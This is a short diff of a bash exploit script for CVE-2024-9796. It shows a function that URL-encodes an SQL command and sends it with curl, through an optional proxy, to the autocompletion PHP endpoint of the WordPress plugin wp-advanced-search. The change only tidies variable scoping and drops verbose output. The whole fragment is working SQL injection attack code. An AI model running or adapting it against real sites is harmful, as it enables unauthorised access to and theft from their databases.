@@ -294,13 +294,12 @@ perform_cve_2024_9796() {
     local t="$sql_cmd"
     t=$(urlencode "$t")
     echo "$t"
-    q=admin
-    f=user_login
-    type=""
-    e=""
+    local q=admin
+    local f=user_login
+    local type=""
+    local e=""
     local url="$target_url/wp-content/plugins/wp-advanced-search/class.inc/autocompletion/autocompletion-PHP5.5.php" 
-    curl -v "$url?q=$q&f=$f&t=$t&type=$type&e=$e" \
-        $proxy_option
+    curl "$url?q=$q&f=$f&t=$t&type=$type&e=$e" $proxy_option
 
 }
 
